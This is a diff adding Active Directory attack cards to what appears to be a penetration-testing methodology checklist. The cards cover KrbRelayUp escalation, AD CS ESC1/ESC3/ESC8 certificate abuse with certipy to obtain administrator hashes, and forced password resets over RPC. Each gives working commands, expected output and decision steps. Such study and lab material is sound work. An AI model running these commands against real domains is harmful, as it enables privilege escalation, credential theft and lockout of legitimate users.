+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SYSTEM shell on the host — dump its credentials and look for the account that moves you onward"
+   },
+   {
+    "set": "done_none",
+    "when": "LDAP signing is enforced, or the host is patched, or MachineAccountQuota is 0 — a complete answer, this path is closed here"
+   },
+   {
+    "set": "review",
+    "when": "The relay step errors ambiguously — confirm the signing state independently of the removed nxc module before retrying"
+   },
+   {
+    "set": "blocked",
+    "when": "No shell on a domain-joined host, or the binary cannot be transferred or runs into AV — do standard local privilege escalation instead"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p password -d domain.local -M ldap-checker",
+    "explanation": "Check the precondition from Kali before transferring anything: is LDAP signing enforced?",
+    "note": "The ldap-checker module is marked [REMOVED] in the NetExec 1.5.1 installed here, so this command will not run as written. Check signing another way — nxc's ldap output, an LDAP bind test, or the DC's policy — before assuming the precondition holds."
+   },
+   {
+    "cmd": "python3 krbrelayx.py -hashes :HASH --target dc01.domain.local -dc-ip $DC_IP",
+    "explanation": "A Kerberos relay toolkit on Linux, for relay scenarios driven from Kali instead of from the target",
+    "note": "krbrelayx.py is not installed, and it solves a related but different problem — it needs a coerced authentication and a key, not a local shell. Do not treat it as a drop-in for KrbRelayUp."
+   }
+  ],
+  "conditional": {
+   "when": "you have a shell as a normal user on a domain-joined Windows host, LDAP signing and channel binding are not enforced on the DC, the host is missing the 2022 Kerberos relay fixes, and MachineAccountQuota is above zero"
+  },
+  "install": "KrbRelayUp.exe is not here — get or build it from https://github.com/Dec0ne/KrbRelayUp and transfer it to the target. krbrelayx is at https://github.com/dirkjanm/krbrelayx. NetExec is installed but its ldap-checker module has been removed in version 1.5.1."
+ },
+ {
+  "id": "v3-adx-10",
+  "phase": "AD Set: Domain Escalation",
+  "title": "ADCS ESC1-ESC8 deep dive",
+  "description": "Active Directory Certificate Services has 8+ escalation paths. ESC1 (enrollee supplies SAN) and ESC8 (HTTP enrollment relay) are the most common. Certipy automates finding and exploiting them all.",
+  "commands": [
+   {
+    "cmd": "certipy-ad find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
+    "explanation": "Always first: enumerate the CA and every template, and let certipy name the ESC for each thing it considers vulnerable. This output selects which command below is the right one"
+   },
+   {
+    "cmd": "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -upn administrator@domain.local",
+    "explanation": "ESC1: the template lets the enrollee supply the Subject Alternative Name, so request a client-auth certificate carrying the administrator's UPN"
+   },
+   {
+    "cmd": "certipy-ad auth -pfx administrator.pfx -dc-ip $DC_IP",
+    "explanation": "Whichever path produced a .pfx: authenticate over PKINIT and read back the account's NT hash for reuse"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Certipy",
+    "url": "https://github.com/ly4k/Certipy"
+   },
+   {
+    "label": "Certify",
+    "url": "https://github.com/GhostPack/Certify"
+   }
+  ],
+  "guides": [
+   {
+    "label": "ADCS Exploitation: Common Attacks",
+    "url": "https://medium.com/@offsecdeer/adcs-exploitation-part-1-common-attacks-b7ae62519828"
+   },
+   {
+    "label": "AD CS Certificate Templates",
+    "url": "https://thehacker.recipes/ad/movement/adcs/certificate-templates"
+   }
+  ],
+  "kind": "check",
+  "objective": "Identify exactly which certificate template misconfiguration this CA has, and run the one escalation that matches it.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Any validated domain credential; template enumeration needs no privilege",
+    "need": "cred"
+   },
+   {
+    "text": "A CA in the domain — the find command tells you, as does the nxc ldap adcs module",
+    "need": "domain"
+   },
+   {
+    "text": "LDAP to the DC for enumeration, plus reachability to the CA host itself for the request",
+    "need": "dc"
+   },
+   {
+    "text": "certipy installed under the name the commands use (see install note)"
+   }
+  ],
+  "expected": "certipy find -vulnerable -stdout prints the Certificate Authorities block, then Certificate Templates, each flagged one carrying a [!] Vulnerabilities line naming ESC1, ESC2, ESC3, ESC4, ESC6, ESC8 and so on with the reason. req prints 'Successfully requested certificate' and saves a .pfx. relay logs the incoming relayed authentication and the certificate it obtained. auth prints the UPN and 'Got hash for ...: aad3b4...:<nthash>'.",
+  "interpretation": "The ESC number is not a choice, it is a diagnosis. Run find, read which ESC it names, then run the one command for that ESC — the commands here cover ESC1, ESC3 and ESC8 and the rest have their own shapes, so if find names something else, look it up rather than improvising with these. If find flags nothing, that is a clean and complete negative: AD CS exists and is configured sanely. Copy names out of the output literally; template and CA names contain spaces and precise casing, and a typo produces a template-not-found error that reads like a permissions failure. Know what each path needs beyond the misconfiguration. ESC1 needs the template to allow enrollee-supplied SANs, to permit client authentication, and to not require manager approval — all three, and find's reason line says which are satisfied. ESC3 needs an enrollment agent template and often a prior agent certificate. ESC8 is not a template problem at all: it needs web enrollment enabled on the CA and a coerced authentication to relay, so it only works alongside a coercion primitive, and it is the HTTP endpoint rather than the template that is at fault. Expect patched-CA behaviour to bite at the authentication step rather than the request step: since the 2022 strong certificate mapping changes, a certificate carrying only a UPN may be issued happily and then fail PKINIT with a name mismatch, so a successful req does not guarantee a usable identity. What you end with is an NT hash and a certificate. The hash is for pass-the-hash or DCSync; the certificate keeps working after a password change, which makes it durable access you should record and mention.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A named ESC exploited and a privileged hash or certificate obtained — go to DCSync or pass-the-hash"
+   },
+   {
+    "set": "done_none",
+    "when": "find enumerated the CA and flagged nothing — AD CS is not a path here, this check is COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "A template is flagged but the request or the PKINIT auth fails — verify the exact names, your enrollment rights, and whether strong mapping is rejecting the certificate"
+   },
+   {
+    "set": "na",
+    "when": "No CA and no Enrollment Services object in the domain — AD CS is not deployed"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -on-behalf-of 'domain\\administrator'",
+    "explanation": "ESC3: the template is an enrollment agent template, so request a certificate on behalf of another principal instead of naming a SAN",
+    "note": "Only applies when find reports ESC3. Needs the enrollment agent certificate first in some configurations."
+   },
+   {
+    "cmd": "certipy-ad relay -target http://ca-server/certsrv/certfnsh.asp -ca 'CA-Name' -template DomainController",
+    "explanation": "ESC8: relay NTLM authentication to the CA's HTTP enrollment endpoint and get a certificate as the coerced machine account",
+    "note": "Only applies when find reports ESC8, which requires HTTP or HTTPS web enrollment to be enabled. Pair it with a coercion primitive from the coercion card. In Certipy 5 the -target takes protocol://host — the certsrv path is appended by the tool, so a full URL to certfnsh.asp is the ntlmrelayx form, not certipy's."
+   }
+  ],
+  "conditional": {
+   "when": "AD CS is deployed and certipy find reports at least one template or CA misconfiguration. Which ESC applies is decided by that output, not chosen in advance — if nothing is flagged, none of them apply"
+  },
+  "scope": "domain",
+  "seeAlso": [
+   {
+    "id": "v3-ad-12",
+    "title": "AD CS (Certificate Services) abuse",
+    "why": "the shorter AD CS overview"
+   }
+  ]
+ },
+ {
+  "id": "v3-adx-11",
+  "phase": "AD Set: Domain Escalation",
+  "title": "ForceChangePassword abuse",
+  "description": "If BloodHound shows a ForceChangePassword edge from your user to a target, you can reset their password without knowing the current one. Immediate lateral movement.",
+  "commands": [
+   {
+    "cmd": "net rpc password 'targetuser' 'NewPassword123!' -U 'domain.local/compromised%password' -S $DC_IP",
+    "explanation": "Reset the target's password over RPC without knowing the current one. 'targetuser' and the new password are placeholders — the new password must satisfy the domain's complexity policy"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u targetuser -p 'NewPassword123!' -d domain.local",
+    "explanation": "Immediately verify the new credential against the DC. An unverified reset is not a credential"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "bloodyAD",
+    "url": "https://github.com/CravateRouge/bloodyAD"
+   },
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Abusing AD-DACL: GenericAll",
+    "url": "https://www.hackingarticles.in/genericall-active-directory-abuse/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use a ForceChangePassword right to set a target user's password to one you know, then confirm the new credential works.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated credential for the principal that holds the right",
+    "need": "cred"
+   },
+   {
+    "text": "The edge confirmed in BloodHound, including any group in the middle of the path",
+    "need": "domain"
+   },
+   {
+    "text": "SAMR or LDAP reachable on the DC — a password reset is a domain operation, so $DC_IP is the target",
+    "need": "dc"
+   }
+  ],
+  "expected": "net rpc password returns silently with status 0 on success and prints NT_STATUS_ACCESS_DENIED when the right is absent. rpcclient prints nothing on success. The nxc verification prints a success line for the new password, with (Pwn3d!) if that user is a local administrator on the DC.",
+  "interpretation": "This is the loudest ACL abuse available and it is irreversible in the way that matters: you cannot restore the original password, because you never knew it. The real user's access breaks, any service running under that account breaks, and the change is plainly visible to whoever owns the box. Before you use it, check whether a quieter route exists over the same right — shadow credentials or targeted Kerberoasting get you authentication as the account without changing anything, and on a shared lab that is the better manners. If you do reset, pick a password that satisfies the domain policy. A reset that fails on complexity or minimum length looks exactly like an access-denied to a tired reader, so if the first attempt is refused, try a longer and more complex value before concluding you lack the right. Minimum password age can also block the change on a password that was recently set. ACCESS_DENIED after a policy-compliant attempt means the edge is not what you believed, usually because it is inherited through a group you are not a member of — re-read the whole BloodHound path. Then verify, immediately, with the authentication check. A reset you have not tested is not a credential, and an account that is disabled, expired or locked will accept the new password in the directory and still refuse to log in, which is a different problem from a failed reset. Finally, look at what the account actually gives you: the point is the target's group memberships and host access, so if the reset succeeds and the account turns out to have no more rights than yours, that is a complete result and the answer is to pick a different edge.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Password reset and verified, and the account gives access you did not have — use it, and record the original username and what you changed"
+   },
+   {
+    "set": "done_none",
+    "when": "The reset worked and the account grants nothing beyond what you already held — complete, go back to the graph for a better edge"
+   },
+   {
+    "set": "review",
+    "when": "The reset is refused or the new password does not authenticate — test a policy-compliant password, then check whether the account is disabled or locked"
+   },
+   {
+    "set": "blocked",
+    "when": "ACCESS_DENIED with a compliant password — the right is not there, re-read the BloodHound path including intermediate groups"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rpcclient -U 'domain.local/compromised%password' $DC_IP -c 'setuserinfo2 targetuser 23 NewPassword123!'",
+    "explanation": "rpcclient's equivalent, using setuserinfo2 level 23. Useful when net rpc gives an unhelpful error, because the two report failures differently",
+    "note": "Same right required. Level 23 sets the password; a wrong level produces a confusing parameter error."
+   },
+   {
+    "cmd": "Set-DomainUserPassword -Identity targetuser -AccountPassword (ConvertTo-SecureString 'NewPassword123!' -AsPlainText -Force)",
+    "explanation": "[WIN · PowerView] Reset the password from a domain-joined Windows host with PowerView",
+    "note": "Needs PowerView.ps1 on that host — it ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1. Defender flags PowerSploit."
+   }
+  ],
+  "conditional": {
+   "when": "BloodHound shows a ForceChangePassword edge (or GenericAll, which includes it) from a principal you control to the target user. Without that edge the reset is simply denied"
+  },
+  "scope": "domain"
+ }
+]
